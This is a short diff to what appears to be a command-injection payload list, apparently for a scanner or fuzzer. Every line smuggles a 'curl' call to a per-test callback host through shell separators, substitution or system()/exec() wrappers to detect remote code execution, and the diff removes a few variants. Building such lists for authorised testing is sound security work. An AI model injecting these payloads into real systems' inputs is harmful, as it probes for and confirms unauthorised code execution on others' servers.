@@ -17,14 +17,10 @@
 ||curl rce___RANDOM_STR__.glc.st;
 ||curl$IFSrce___RANDOM_STR__.glc.st;
 | curl rce___RANDOM_STR__.glc.st
-|curl rce___RANDOM_STR__.glc.st
 |curl rce___RANDOM_STR__.glc.st|
 |curl rce___RANDOM_STR__.glc.st;
 ;|curl rce___RANDOM_STR__.glc.st|
 ; curl rce___RANDOM_STR__.glc.st
-;curl rce___RANDOM_STR__.glc.st
-;curl rce___RANDOM_STR__.glc.st|
-;curl rce___RANDOM_STR__.glc.st;
 $;curl rce___RANDOM_STR__.glc.st
 $(curl rce___RANDOM_STR__.glc.st)
 & curl rce___RANDOM_STR__.glc.st
@@ -37,6 +33,5 @@ $(curl rce___RANDOM_STR__.glc.st)
 ;system('curl rce___RANDOM_STR__.glc.st')
 ;exec('curl%20rce___RANDOM_STR__.glc.st')
 |curl rce___RANDOM_STR__.glc.st\n
-`curl rce___RANDOM_STR__.glc.st`
 %0acurl rce___RANDOM_STR__.glc.st%0a
 &curl rce___RANDOM_STR__.glc.st&
